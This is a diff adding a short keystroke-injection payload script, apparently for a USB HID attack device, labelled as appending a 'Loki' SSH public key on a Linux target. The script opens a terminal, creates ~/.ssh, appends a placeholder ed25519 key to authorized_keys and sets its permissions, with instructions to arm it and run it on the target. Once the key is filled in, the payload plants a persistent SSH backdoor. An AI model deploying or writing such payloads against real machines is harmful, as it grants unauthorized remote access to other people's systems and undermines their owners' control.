@@ -1,0 +1,11 @@
+REM TITLE: Appends the Loki public key to ~/.ssh/authorized_keys (replace the key placeholder first)
+REM OS: Linux
+REM RISK: medium - changes the system
+REM REQUIRES: Linux terminal, SSH public key placeholder (edit)
+REM USAGE: arm + run on the target; replace the key placeholder first
+DELAY 500
+CTRL ALT t
+DELAY 1000
+STRINGLN mkdir -p ~/.ssh
+STRINGLN echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAILOKI_REPLACE_ME loki@loki' >> ~/.ssh/authorized_keys
+STRINGLN chmod 700 ~/.ssh && chmod 600 ~/.ssh/authorized_keys
